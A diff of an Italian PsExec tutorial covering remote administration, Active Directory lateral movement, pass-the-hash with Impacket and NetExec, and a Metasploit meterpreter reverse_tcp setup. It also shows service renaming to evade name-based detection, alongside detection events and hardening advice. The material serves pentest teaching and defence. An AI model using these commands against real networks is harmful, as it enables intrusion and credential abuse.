-Il caso d'uso più classico di `psexec cmd`: una shell a riga di comando sul computer remoto, per eseguire comandi su Windows da remoto (`remote command execution`).
-
-```cmd
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! cmd.exe
-```
-
-```text
-Microsoft Windows [Version 10.0.19045.3803]
-(c) Microsoft Corporation. All rights reserved.
-
-C:\Windows\system32> hostname
-WKSTN-FINANCE-02
-```
-
-Se invece ti serve un singolo comando e poi uscire, passalo come argomento. Il percorso dei file deve essere assoluto sul target:
-
-```cmd
-:: Network configuration
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! ipconfig /all
-
-:: Logged-on users
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! query user
-
-:: Local administrators group
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! net localgroup administrators
-
-:: Run a command that needs cmd.exe features such as pipes
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! cmd /c "dir C:\Users | findstr /i admin"
-```
-
-## PsExec con PowerShell: eseguire script da remoto
-
-PsExec non ha un parametro dedicato a PowerShell: gli passi `powershell.exe` come programma da eseguire (`psexec powershell`). Per un comando singolo:
-
-```cmd
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "Get-Process | Select-Object -First 5"
-```
-
-Per eseguire uno script `.ps1`, prima lo copi sul target tramite la share amministrativa, poi lo lanci con il suo percorso assoluto. Il parametro `-c` di PsExec serve solo per copiare ed eseguire un eseguibile, non uno script:
-
-```cmd
+:: Uno script
 copy C:\Tools\inventory.ps1 \\192.168.10.50\C$\Windows\Temp\inventory.ps1
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Windows\Temp\inventory.ps1
+PsExec.exe \\192.168.10.50 -u CORP\administrator powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Windows\Temp\inventory.ps1
 ```
 
-Con `-s` lo script gira come SYSTEM. Se invece parti da Linux, `psexec.py` accetta il comando direttamente come argomento (`psexec.py ... "powershell.exe -c Get-Date"`).
-
-## Eseguire EXE e batch file da remoto
-
-Con `-c` PsExec copia l'eseguibile locale sul target (nella cartella Windows, via `ADMIN$`) e lo esegue:
+### Lanciare programmi, batch e MSI
 
 ```cmd
-:: Copy and run a local executable
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! -c C:\Tools\agent.exe
+:: Copia un programma dal tuo PC e lo esegue
+PsExec.exe \\192.168.10.50 -u CORP\administrator -c C:\Tools\agent.exe
 
-:: Same, but do not wait for it to finish
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! -d -c C:\Tools\agent.exe
+:: Un file batch che si trova già là
+PsExec.exe \\192.168.10.50 -u CORP\administrator cmd /c C:\Scripts\cleanup.bat
 
-:: Overwrite a copy that already exists on the target
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! -c -f C:\Tools\agent.exe
-```
-
-Per un file batch già presente sul target, lo lanci tramite `cmd /c` con il percorso assoluto:
-
-```cmd
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! cmd /c C:\Scripts\cleanup.bat
-```
-
-Questo è anche il modo in cui gruppi ransomware reali (per esempio Medusa) usano PsExec: copiano uno script batch sui target e lo eseguono come SYSTEM su decine di macchine in pochi secondi.
-
-## Installare software MSI da remoto
-
-Anche qui `-c` non va usato con un `.msi`, perché un pacchetto MSI non è un eseguibile: si copia il file sul target e si chiama `msiexec` con il percorso assoluto.
-
-```cmd
+:: Un pacchetto MSI, senza finestre e senza riavvio
 copy C:\Installers\7z2501-x64.msi \\192.168.10.50\C$\Windows\Temp\7z2501-x64.msi
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! msiexec /i C:\Windows\Temp\7z2501-x64.msi /qn /norestart
+PsExec.exe \\192.168.10.50 -u CORP\administrator msiexec /i C:\Windows\Temp\7z2501-x64.msi /qn /norestart
 ```
 
-`/qn` installa senza interfaccia grafica e `/norestart` evita il riavvio. È un metodo usato davvero per distribuire software, ed è lo stesso schema con cui un attaccante piazza un payload che si finge un aggiornamento.
+I percorsi dopo il comando sono sempre quelli del computer remoto.
 
-## PsExec in Active Directory e lateral movement
+### Più computer insieme
 
-In un engagement su [Active Directory](https://hackita.it/articoli/active-directory/), PsExec si colloca nella fase di movimento laterale (MITRE ATT\&CK T1021.002, SMB/Windows Admin Shares): dopo aver ottenuto credenziali amministrative con [Kerberoasting](https://hackita.it/articoli/kerberoasting/), [dump delle credenziali](https://hackita.it/articoli/credential-dumping/) o un attacco su [Kerberos](https://hackita.it/articoli/kerberos/), lo usi per spostarti da una macchina all'altra.
+Scrivi un nome per riga in un file di testo e passalo con la chiocciola:
 
 ```cmd
-PsExec.exe \\DC01.corp.local -u CORP\administrator -p Summer2026! cmd.exe
+PsExec.exe @targets.txt -u CORP\administrator hostname
 ```
 
-Con accesso a un Domain Controller, il passo tipico è un [DCSync](https://hackita.it/articoli/dcsync/) per estrarre tutti gli hash del dominio. Prima, con [BloodHound](https://hackita.it/articoli/bloodhound/) puoi mappare quali host ti avvicinano di più a un Domain Admin, così non spruzzi PsExec a caso su tutta la rete (e non generi rumore inutile).
+Con `\\*` il comando parte su tutti i computer del dominio. Provalo prima su uno solo: un errore lì diventa un errore ovunque.
 
-## Pass-the-Hash con Impacket PsExec
+### Attivare servizi e riavviare un PC a distanza
 
-Il PsExec di Sysinternals vuole una password in chiaro. Per il `pass the hash`, cioè autenticarti con il solo hash NTLM senza conoscere la password, serve `psexec.py` di [Impacket](https://hackita.it/articoli/impacket/).
+Sono i lavori per cui un amministratore apre PsExec più spesso, di solito quando gli altri accessi sono ancora spenti:
+
+```cmd
+:: Abilita PowerShell Remoting
+PsExec.exe \\192.168.10.50 -u CORP\administrator -s powershell.exe -NoProfile -Command "Enable-PSRemoting -Force"
+
+:: Abilita il Desktop remoto
+PsExec.exe \\192.168.10.50 -u CORP\administrator -s reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+
+:: Aggiorna i criteri di gruppo
+PsExec.exe \\192.168.10.50 -u CORP\administrator gpupdate /force
+
+:: Riavvia fra un minuto: qui PsExec non serve
+shutdown /r /m \\192.168.10.50 /t 60
+```
+
+Per il Desktop remoto deve essere aperta anche la sua regola nel firewall. Chi attacca usa gli stessi comandi per aprirsi una seconda strada: se li trovi nei log, chiedi chi li ha lanciati.
+
+## PsExec: Access is denied e altri errori
+
+**Access is denied** (accesso negato) ha tre cause frequenti:
+
+1. **L'account non è amministratore** su quel computer. Lo verifichi con `net use`, come sopra.
+2. **È un account locale e Windows gli toglie i diritti dalla rete.** È una protezione di UAC: vale per gli account locali, non per quelli di dominio. La soluzione pulita è un account di dominio che sia amministratore di quel PC.
+3. **L'antivirus blocca** la copia del file o la creazione del servizio. Guarda i suoi avvisi sul computer remoto.
+
+Per sapere se la protezione di UAC è attiva, sul computer remoto:
+
+```cmd
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy
+```
+
+Se il valore non esiste o è 0, la protezione c'è. Con 1 è spenta: va bene in laboratorio, non in azienda, perché riapre la strada agli account locali rubati.
+
+| Messaggio | Che cosa controllare |
+| --- | --- |
+| PsExec non è riconosciuto come comando | Il prompt non trova il file: entra nella cartella in cui lo hai estratto, oppure copialo in `C:\Windows\System32` |
+| `The network path was not found` | Computer spento, nome sbagliato o porta 445 chiusa. Prova con l'indirizzo IP |
+| `Couldn't install PSEXESVC service` | Permessi, antivirus o condivisione `ADMIN$` disattivata |
+| `The specified service already exists` | È rimasto il servizio di prima: toglilo con `sc delete PSEXESVC` |
+| `The handle is invalid` | Riprova con `-h` o con `-i` |
+
+## PsExec nel pentest: movimento laterale
+
+Il [movimento laterale](/articoli/lateral-movement/) è passare da un computer violato agli altri. Con una password o un hash da amministratore, PsExec ti dà una shell SYSTEM in pochi secondi. I comandi che seguono sono per laboratori, CTF e test autorizzati per iscritto.
+
+Le credenziali arrivano di solito da un [dump delle credenziali](/articoli/credential-dumping/), dal [Kerberoasting](/articoli/kerberoasting/) o da una password riusata. Prima di lanciarlo ovunque, chiedi a [BloodHound](/articoli/bloodhound/) quale macchina ti avvicina all'obiettivo: ogni tentativo lascia tracce.
+
+### impacket-psexec da Kali
+
+Da Linux si usa `psexec.py` di [Impacket](/articoli/impacket/), che su Kali si chiama `impacket-psexec`. Fa la stessa cosa con un servizio diverso, e al posto della password accetta anche l'hash o un ticket:
 
 ```bash
-psexec.py -hashes :41aed72cec76816423703d8e545eea31 CORP/administrator@192.168.10.50
+# La password viene chiesta
+impacket-psexec CORP/administrator@192.168.10.50
+
+# Con l'hash NT (pass the hash)
+impacket-psexec -hashes :<NTHASH> CORP/administrator@192.168.10.50
+
+# Con un ticket Kerberos già in tuo possesso
+export KRB5CCNAME=administrator.ccache
+impacket-psexec -k -no-pass CORP.LOCAL/administrator@fileserver01.corp.local
+
+# Un comando solo, senza aprire la shell
+impacket-psexec CORP/administrator@192.168.10.50 "ipconfig /all"
 ```
 
 ```text
@@ -311,61 +253,128 @@ C:\Windows\system32> whoami
 nt authority\system
 ```
 
-Dopo i due punti c'è l'hash NT (la parte LM prima dei due punti si lascia vuota). Con la password invece, mettila tra apici singoli, perché la shell Bash interpreta il `!`:
+Il [pass the hash](/articoli/pass-the-hash/) funziona perché Windows, con l'autenticazione NTLM, usa l'hash e non la password. Con [Kerberos](/articoli/kerberos/) usa il nome del computer, mai l'IP. Dalla shell, `lget` scarica un file e `lput` lo carica. Se le lettere accentate escono sbagliate, aggiungi `-codec ibm850`.
+
+### Trovare dove le credenziali funzionano
+
+[NetExec](/articoli/netexec/) prova un account su tutta la rete. Dove compare `Pwn3d!` sei amministratore, quindi PsExec funzionerà:
 
 ```bash
-psexec.py 'CORP/administrator:Summer2026!@192.168.10.50'
+nxc smb 192.168.10.0/24 -u administrator -H <NTHASH>
+
+# Esegue un comando
+nxc smb 192.168.10.50 -u administrator -H <NTHASH> -x "whoami" --exec-method smbexec
 ```
 
-Con Kerberos, partendo da un ticket già in cache:
+Conosci prima la regola di blocco degli account. Un hash sbagliato provato più volte può bloccare un utente vero.
 
-```bash
-export KRB5CCNAME=administrator.ccache
-psexec.py -k -no-pass CORP.LOCAL/administrator@fileserver01.corp.local
-```
+### PsExec con Metasploit
 
-Nota il nome del servizio e del binario caricati: sono casuali a ogni esecuzione, a differenza del `PSEXESVC` fisso di PsExec. Se vuoi scegliere tu i nomi, Impacket ha `-service-name` e `-remote-binary-name`. Il flusso tipico, dopo aver estratto un hash con [Mimikatz](https://hackita.it/articoli/mimikatz/):
-
-```bash
-# Validate the hash on the whole subnet; "Pwn3d!" marks admin access
-nxc smb 192.168.10.0/24 -u administrator -H 41aed72cec76816423703d8e545eea31
-
-# Pass the hash onto a host that answered Pwn3d!
-psexec.py -hashes :41aed72cec76816423703d8e545eea31 CORP/administrator@192.168.10.52
-```
-
-La validazione di massa si fa con [NetExec](https://hackita.it/articoli/netexec/) (il successore di [CrackMapExec](https://hackita.it/articoli/crackmapexec/)). Se preferisci non copiare nessun binario sul target, [smbexec](https://hackita.it/articoli/smbexec/) e [wmiexec](https://hackita.it/articoli/wmiexec/) fanno lo stesso lavoro con meno impronta.
-
-## PsExec con Metasploit
-
-[Metasploit](https://hackita.it/articoli/metasploit/) ha il modulo `exploit/windows/smb/psexec`, che automatizza upload, creazione del servizio e sessione, e accetta sia password sia hash NTLM.
+Il modulo di [Metasploit](/articoli/metasploit/) fa lo stesso lavoro e ti lascia una sessione Meterpreter. In `SMBPass` puoi mettere la password o la coppia di hash:
 
 ```text
-msf6 > use exploit/windows/smb/psexec
-msf6 exploit(windows/smb/psexec) > set RHOSTS 192.168.10.50
-msf6 exploit(windows/smb/psexec) > set SMBDomain CORP
-msf6 exploit(windows/smb/psexec) > set SMBUser administrator
-msf6 exploit(windows/smb/psexec) > set SMBPass aad3b435b51404eeaad3b435b51404ee:41aed72cec76816423703d8e545eea31
-msf6 exploit(windows/smb/psexec) > set payload windows/x64/meterpreter/reverse_tcp
-msf6 exploit(windows/smb/psexec) > set LHOST 192.168.10.5
-msf6 exploit(windows/smb/psexec) > run
+msf > use exploit/windows/smb/psexec
+set RHOSTS 192.168.10.50
+set SMBDomain CORP
+set SMBUser administrator
+set SMBPass <LMHASH>:<NTHASH>
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.10.5
+run
 ```
 
-Sotto il cofano fa quello che hai già visto: `ADMIN$`, servizio, named pipe. È comodo quando vuoi direttamente una sessione Meterpreter invece di una semplice shell. Il modulo ha però un payload eseguibile da caricare sul target, quindi un antivirus lo ferma più facilmente di una shell `psexec.py`.
+Carica un programma sul bersaglio, quindi un antivirus lo ferma più facilmente.
 
-## PSEXESVC.exe: cos'è, come funziona e come rilevarlo
+### Fare la stessa cosa senza PsExec
 
-`PSEXESVC.exe` (a volte cercato come `psexecsvc exe`) è il servizio che PsExec installa sul target. Il binario è incorporato dentro `PsExec.exe`: al momento dell'esecuzione viene copiato in `ADMIN$`, cioè in `C:\Windows\PSEXESVC.exe`, registrato come servizio chiamato `PSEXESVC` e avviato. È il programma che riceve il tuo comando dalla pipe, lo esegue e rimanda l'output.
+PsExec automatizza una cosa che Windows sa già fare con `sc.exe`. Se non puoi portare strumenti, crea tu il servizio:
 
-| Elemento             | Valore tipico                                          |
-| -------------------- | ------------------------------------------------------ |
-| Servizio             | `PSEXESVC` (cambia con `-r`)                           |
-| Percorso del binario | `C:\Windows\PSEXESVC.exe`                              |
-| Account del servizio | `LocalSystem`                                          |
-| Tipo di avvio        | manuale (`demand start`)                               |
-| Named pipe           | `\PSEXESVC` e `\PSEXESVC-HOST-PID-stdin/stdout/stderr` |
+```cmd
+:: Crea il servizio, lo avvia e legge il risultato
+sc.exe \\TARGET create HTSvc binPath= "cmd.exe /c whoami > C:\Windows\Temp\o.txt" start= demand
+sc.exe \\TARGET start HTSvc
+type \\TARGET\C$\Windows\Temp\o.txt
 
-Di solito sparisce da solo a fine esecuzione. Se la connessione si interrompe o il processo viene ucciso, può restare il servizio o il file: controlli e pulisci (sul tuo lab o sul sistema autorizzato) così:
+:: Pulisce
+sc.exe \\TARGET delete HTSvc
+del \\TARGET\C$\Windows\Temp\o.txt
+```
+
+L'avvio finisce con un errore di tempo scaduto, perché `cmd.exe` non è un vero servizio. Il comando però è già stato eseguito. Se invece la macchina esce su Internet, PsExec si può lanciare senza scaricarlo:
+
+```cmd
+\\live.sysinternals.com\tools\PsExec64.exe -accepteula \\HOST -s cmd.exe /c whoami
+```
+
+### Cambiare nome al servizio: che cosa resta visibile
+
+In un test concordato puoi verificare se chi difende cerca solo il nome `PSEXESVC`:
+
+```cmd
+PsExec64.exe -accepteula \\HOST -r WinSvc$ -s cmd.exe /c ipconfig
+```
+
+```bash
+impacket-psexec CORP/administrator@192.168.10.50 -service-name HTSvc -remote-binary-name svcvol.exe
+```
+
+Il nome cambia, il resto no. Windows registra comunque un servizio nuovo. Nel codice di Impacket 0.13.1 restano uguali anche i nomi delle pipe: quella principale si chiama `RemCom_communicaton`, con un errore di battitura che nessun programma normale ha.
+
+## Alternative a PsExec
+
+| Strumento | Porta | Copia un file | Crea un servizio | Quando sceglierlo |
+| --- | --- | --- | --- | --- |
+| PsExec | 445 | Sì | Sì | Sei su Windows e ti serve SYSTEM subito |
+| impacket-psexec | 445 | Sì | Sì | Sei su Linux, o hai solo l'hash |
+| [smbexec](/articoli/smbexec/) | 445 | No | Sì, a ogni comando | Il programma caricato viene bloccato |
+| [wmiexec](/articoli/wmiexec/) | 135 e 445 | No | No | Vuoi evitare il servizio |
+| [dcomexec](/articoli/dcomexec/) | 135 e 445 | No | No | WMI è bloccato |
+| [Evil-WinRM](/articoli/evilwinrm/) | 5985 | No | No | WinRM è attivo e vuoi PowerShell |
+
+Per amministrare ogni giorno i tuoi computer la scelta migliore è PowerShell Remoting: niente file copiati e niente servizi creati. PsExec resta comodo quando WinRM è spento o ti serve SYSTEM.
+
+## PSEXESVC.exe: riconoscere PsExec nei log
+
+`PSEXESVC.exe` è la parte di PsExec che gira sul computer remoto, in `C:\Windows`. Se la trovi e nessun amministratore usa PsExec, trattala come un'intrusione finché non hai una spiegazione.
+
+| Evento | Registro | Che cosa ti dice |
+| --- | --- | --- |
+| 7045 | System | È stato installato un servizio: nome, file e account |
+| 4697 | Security | La stessa cosa, se il controllo «Security System Extension» è acceso |
+| 4624 tipo 3 | Security | Accesso dalla rete: chi e da dove |
+| 4672 | Security | L'accesso aveva diritti da amministratore |
+| 5145 | Security | File aperto o scritto in `ADMIN$` |
+| Sysmon 11 | Sysmon | File creato in `C:\Windows` |
+| Sysmon 17 e 18 | Sysmon | Pipe creata o usata |
+
+Parti dal 7045, che non richiede configurazione. Cerca tutti i servizi nuovi, non solo quelli con il nome famoso:
+
+```powershell
+Get-WinEvent -FilterHashtable @{LogName='System'; Id=7045} |
+    Select-Object TimeCreated, Message
+```
+
+Poi unisci i segnali: un accesso di tipo 3, un file nuovo in `C:\Windows` e un servizio nuovo nello stesso minuto sono PsExec o un suo simile, con qualsiasi nome. Che cosa vuol dire tipo 3 è nella guida ai [tipi di logon](/articoli/logon-type-windows/).
+
+### Le tracce che sfuggono spesso
+
+Abbiamo aperto il programma ufficiale per vedere che cosa scrive, senza eseguirlo. Oltre al servizio usa un file di chiave:
+
+- **`PSEXEC-<HOST>-<8 cifre>.key`** in `C:\Windows`. Il nome segue sempre questo schema, quindi è un buon indizio anche se il servizio ha un altro nome.
+- **`\pipe\PSEXESVC`**, la pipe di PsExec. Per Impacket cerca `RemCom_`.
+- **`EulaAccepted`** nel registro del computer da cui è partito l'attacco: dice che lì qualcuno ha usato PsExec.
+
+```powershell
+# Sul computer colpito
+Get-ChildItem C:\Windows\PSEXEC-*.key
+
+# Sul computer di partenza, con l'utente sospetto
+reg query HKCU\Software\Sysinternals\PsExec /v EulaAccepted
+```
+
+### Togliere un servizio rimasto
+
+Se la connessione cade, il servizio può restare. Se sospetti un attacco, prima salva file e log, poi:
 
 ```cmd
 sc query PSEXESVC
@@ -374,131 +383,49 @@ sc delete PSEXESVC
 del C:\Windows\PSEXESVC.exe
 ```
 
-Come distinguere l'uso legittimo da uno malevolo? Il vero `PSEXESVC.exe` è firmato da Microsoft: se la firma manca o non è valida, è un campanello d'allarme.
-
-```powershell
-# Check the digital signature of the service binary
-Get-AuthenticodeSignature C:\Windows\PSEXESVC.exe | Format-List Status, SignerCertificate
-```
-
-Anche se firmato, la sua presenza su una workstation dove nessun amministratore lo usa è già un indicatore. Microsoft stessa avverte che molti antivirus segnalano PsTools come "remote admin": i tool non contengono virus, ma sono stati usati dai virus, e per questo scatta l'allarme. Gli equivalenti Impacket usano invece nomi casuali per servizio e binario, e pipe `RemCom_*` al posto di `PSEXESVC`, quindi una regola basata solo sul nome `PSEXESVC` non li vede.
-
-## PsExec vs WMIExec, SMBExec e WinRM
-
-| Tool                                                 | Protocollo   | Copia un binario    | Crea un servizio    | Discrezione | Pass the Hash |
-| ---------------------------------------------------- | ------------ | ------------------- | ------------------- | ----------- | ------------- |
-| PsExec (Sysinternals)                                | SMB 445      | Sì (`PSEXESVC.exe`) | Sì                  | Bassa       | No            |
-| psexec.py (Impacket)                                 | SMB 445      | Sì (nome casuale)   | Sì                  | Bassa/media | Sì            |
-| [smbexec](https://hackita.it/articoli/smbexec/)      | SMB 445      | No                  | Sì (a ogni comando) | Media       | Sì            |
-| [wmiexec](https://hackita.it/articoli/wmiexec/)      | RPC/WMI 135  | No                  | No                  | Alta        | Sì            |
-| [dcomexec](https://hackita.it/articoli/dcomexec/)    | RPC/DCOM 135 | No                  | No                  | Alta        | Sì            |
-| [Evil-WinRM](https://hackita.it/articoli/evilwinrm/) | HTTP 5985    | No                  | No                  | Media       | Sì            |
-| [SSH](https://hackita.it/articoli/ssh/)              | TCP 22       | No                  | No                  | Molto alta  | No            |
-
-**PsExec vs WMIExec.** `wmiexec` non crea servizi e non copia binari, quindi non genera l'Event ID 7045: è la scelta quando vuoi essere discreto. Contro: usa RPC (porta 135 più porte dinamiche) e scrive l'output in un file temporaneo.
-
-**PsExec vs SMBExec.** `smbexec` usa lo stesso canale SMB ma non lascia un binario su disco: crea un servizio per ogni comando. Meno artifact sul filesystem, ma più eventi di creazione servizio.
-
-**PsExec vs WinRM.** WinRM usa HTTP/HTTPS (porte 5985/5986) ed è di solito attivo sui server, non sui client Windows. Ti dà una PowerShell remota completa e non crea servizi. PsExec resta utile quando SMB è aperto ma WinRM e RPC sono bloccati, o quando vuoi eseguire come SYSTEM con una sola riga.
-
-Se la discrezione non è una priorità in quella fase dell'engagement, PsExec resta la scelta più diretta e affidabile.
-
-## Rilevamento di PsExec: Event ID 7045 e Windows Logs
-
-Per il blue team PsExec non è invisibile. Gli indicatori principali:
-
-| Evento                      | Log      | Cosa indica                                                                                                    |
-| --------------------------- | -------- | -------------------------------------------------------------------------------------------------------------- |
-| Event ID 7045               | System   | Nuovo servizio installato (per PsExec: `ServiceName: PSEXESVC`)                                                |
-| Event ID 4697               | Security | Servizio installato, se l'audit è attivo                                                                       |
-| Event ID 4624, Logon Type 3 | Security | Accesso di rete sul target, vedi i [tipi di logon di Windows](https://hackita.it/articoli/logon-type-windows/) |
-| Event ID 4672               | Security | Privilegi speciali assegnati alla sessione                                                                     |
-| Event ID 5145               | Security | Accesso alla share `ADMIN$` (serve l'audit delle share)                                                        |
-| Sysmon Event ID 11          | Sysmon   | Creazione del file `PSEXESVC.exe`                                                                              |
-| Sysmon Event ID 17 e 18     | Sysmon   | Named pipe creata e connessa, pattern `PSEXESVC`                                                               |
-
-L'Event ID 7045 è il più affidabile: ogni volta che PsExec (o un tool equivalente) crea un servizio, nel log System compaiono nome del servizio, percorso del binario e account. Lo stesso evento è alla base delle regole di rilevamento del movimento laterale via servizi, ed è per questo che le campagne ransomware che abusano di PsExec lasciano sempre una traccia in 7045. Per cercarlo sul target:
-
-```powershell
-# Look for PSEXESVC service installations in the System log
-Get-WinEvent -FilterHashtable @{LogName='System'; Id=7045} |
-    Where-Object { $_.Message -match 'PSEXESVC' } |
-    Select-Object TimeCreated, Message
-```
-
-Un nome di servizio custom con `-r` riduce il match sulle firme statiche, ma non elimina l'evento:
-
-```cmd
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! -r WindowsUpdateSvc cmd.exe
-```
-
-L'Event ID 7045 scatta lo stesso, con `ServiceName: WindowsUpdateSvc`. Per questo una regola di detection seria non guarda solo il nome ma un insieme di segnali: servizio creato da un accesso di rete (Logon Type 3), binario in `C:\Windows` appena scritto da `ADMIN$`, pipe anomale.
-
-## Risoluzione problemi PsExec: errori comuni
-
-**"Access is denied" / "System error 5 has occurred"**
-Credenziali sbagliate, oppure l'account non è amministratore locale. Verifica con `net use \\target\ADMIN$ /user:DOMINIO\utente password`. Su Windows con UAC il filtro sul token remoto (`LocalAccountTokenFilterPolicy`, valore 0 di default) toglie i privilegi amministrativi agli account locali, anche se sono nel gruppo Administrators: funziona con un account di dominio amministratore, oppure impostando il valore a 1 su una macchina di laboratorio. Fuori dal lab, riduce la sicurezza: non farlo senza motivo.
-
-```cmd
-reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
-```
-
-**"Couldn't install PsExec service: Access is denied"**
-Oltre ai permessi, spesso è un antivirus o un EDR che blocca la creazione del servizio o la scrittura su `ADMIN$`. Controlla gli avvisi del prodotto di sicurezza sul target, e verifica che `ADMIN$` sia scrivibile.
-
-**"The network path was not found"**
-Target spento, firewall che blocca la 445, oppure il nome host non si risolve. Prova `ping`, poi `nmap -p445 target`, poi usa direttamente l'IP.
-
-**"The specified service already exists"**
-Un'esecuzione precedente non ha ripulito. Controlla con `sc query PSEXESVC` e rimuovi con `sc delete PSEXESVC` prima di riprovare.
-
-**"The handle is invalid"**
-Spesso un problema di UAC o di versione di Windows. Prova con `-h` (token elevato) oppure passa a `psexec.py` di Impacket.
-
-**Il servizio non parte**
-Se il file `PSEXESVC.exe` viene messo in quarantena dall'antivirus subito dopo la copia, il servizio non si avvia. Guarda i log del prodotto di sicurezza, poi `sc query PSEXESVC`.
-
-**Impacket "STATUS\_LOGON\_FAILURE"**
-Hash o password non validi su quel target, oppure account bloccato. Valida prima con `nxc smb target -u utente -H hash`, così non rischi di bloccare un account con tentativi ripetuti.
-
 ## Come difendersi da PsExec
 
-* Non riusare la stessa password dell'amministratore locale su più macchine: è la condizione che rende possibile ogni catena di movimento laterale vista sopra. Usa LAPS per avere password uniche per ogni computer
-* Lascia `LocalAccountTokenFilterPolicy` a 0 (il valore di default): il filtro UAC remoto sugli account locali ferma molti tentativi con credenziali locali riutilizzate
-* Monitora l'Event ID 7045 (e il 4697) su tutti gli endpoint, con allarme sui servizi creati da accessi di rete e sui binari scritti in `C:\Windows` da `ADMIN$`
-* Limita il traffico SMB tra workstation: le workstation devono parlare solo con i server autorizzati, così un host compromesso non si propaga a raggiera
-* Applica il privilegio minimo: se un account non deve essere Domain Admin, non deve esserlo. Riduce molto la superficie di pass the hash
-* Attiva SMB signing obbligatorio: non blocca PsExec con credenziali valide, ma chiude la strada al relay NTLM verso SMB
-* Metti in blocklist o in allowlist controllata `PsExec.exe` con l'EDR o con AppLocker, e consenti l'uso solo dalle postazioni degli amministratori
+PsExec non sfrutta una falla: usa credenziali valide. Togliere il programma serve a poco, conta rendere inutili le password rubate. In ordine di importanza:
 
-## FAQ
+1. **Password diverse per ogni amministratore locale**, con [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview), che le cambia da solo. Così un hash rubato vale per un PC solo.
+2. **Porta 445 chiusa tra i PC degli utenti.** Quasi mai due postazioni devono parlarsi, e il firewall di Windows basta.
+3. **`LocalAccountTokenFilterPolicy` a 0** o assente, come nasce Windows.
+4. **La regola di Defender** che blocca i processi creati da PsExec e WMI. Accendila prima in sola registrazione.
+5. **Amministratori del dominio solo sui server che ne hanno bisogno**, mai sui PC comuni.
 
-**PsExec è un virus?**
-No. È un tool Microsoft firmato. Molti antivirus lo segnalano come "remote admin" perché è stato usato spesso da malware e ransomware. Scaricalo sempre dalla pagina ufficiale Sysinternals.
+La regola di Defender si accende così, da PowerShell come amministratore:
 
-**Dove si scarica PsExec e come si installa?**
-Dalla pagina ufficiale Microsoft: scarichi `PSTools.zip`, estrai `PsExec.exe` (o `PsExec64.exe`) e lo copi in una cartella del `PATH`. Non c'è installer. Alla prima esecuzione serve accettare l'EULA, oppure usare `-accepteula`.
+```powershell
+# Prima solo registrazione, per vedere che cosa bloccherebbe
+Add-MpPreference -AttackSurfaceReductionRules_Ids d1e49aac-8f56-4280-b9ba-993a6d77406c -AttackSurfaceReductionRules_Actions AuditMode
+```
 
-**PsExec richiede sempre la password in chiaro?**
-Sysinternals PsExec sì. `psexec.py` di Impacket supporta il pass the hash con `-hashes :NTHASH` e Kerberos con `-k`.
+Quando non vedi più usi legittimi, passa da `AuditMode` a `Enabled`. Non usarla se gestisci i PC con Microsoft Configuration Manager: il suo client dipende da WMI.
 
-**Qual è la differenza tra PsExec e psexec.py?**
-PsExec è un binario Windows firmato Microsoft, vuole la password e copia `PSEXESVC.exe`. `psexec.py` è uno script Python che gira anche da Linux, supporta pass the hash e usa il binario RemCom con nomi casuali per servizio e file.
+## Domande frequenti su PsExec
 
-**PsExec funziona con SMB signing attivo?**
-Sì. L'SMB signing impedisce gli attacchi di relay, non l'autenticazione legittima: con credenziali valide PsExec funziona anche con signing obbligatorio.
+### PsExec è un virus o è sicuro?
 
-**PsExec richiede un Domain Admin?**
-No, basta essere amministratore locale sul target. Un Domain Admin lo è automaticamente su ogni macchina del dominio, ma per una singola workstation è sufficiente l'amministratore locale di quella macchina.
+È uno strumento Microsoft firmato, quindi è sicuro se lo scarichi dal sito ufficiale. Gli antivirus lo segnalano perché molti attaccanti lo usano.
 
-**Come posso evitare l'Event ID 7045?**
-Con PsExec non puoi: la creazione del servizio è il suo meccanismo. Se non vuoi creare servizi usa `wmiexec` o Evil-WinRM. Un nome di servizio custom con `-r` riduce il match sulle firme note, ma l'evento resta registrato.
+### Come uso PsExec con un altro utente?
 
-**PsExec lascia tracce permanenti?**
-Il binario `PSEXESVC.exe` viene rimosso a fine esecuzione, ma restano il file Prefetch (`PSEXESVC.exe-*.pf` in `C:\Windows\Prefetch`) e gli eventi nei log (7045, 4624, 5145) fino alla rotazione.
+Con `-u DOMINIO\utente`. La password ti viene chiesta. Per i diritti completi di amministratore aggiungi `-h`.
 
-**Quali sono le alternative a PsExec?**
-`wmiexec` per la massima discrezione, Evil-WinRM per una shell interattiva con trasferimento file, `smbexec` come compromesso. Sul lato amministrativo, PowerShell Remoting e Invoke-Command sono le alternative native.
+### PsExec funziona con l'hash al posto della password?
 
-**Come si rileva PsExec nella mia rete?**
-Cerca l'Event ID 7045 con servizio `PSEXESVC` o con nomi di servizio sospetti creati da accessi di rete, la pipe `PSEXESVC` in Sysmon e le scritture su `ADMIN$`. Poi riduci la superficie: LAPS, SMB limitato tra workstation e `PsExec.exe` consentito solo agli amministratori.
+Quello di Sysinternals non ha un'opzione per l'hash. `impacket-psexec` sì, con `-hashes`.
+
+### PsExec è incluso in Windows 11?
+
+No, va scaricato a parte. Poi si usa come nelle versioni precedenti.
+
+### PsExec lascia tracce?
+
+Sì: almeno l'evento 7045 e l'accesso dalla rete. Cambiare nome al servizio non li toglie.
+
+## Fonti
+
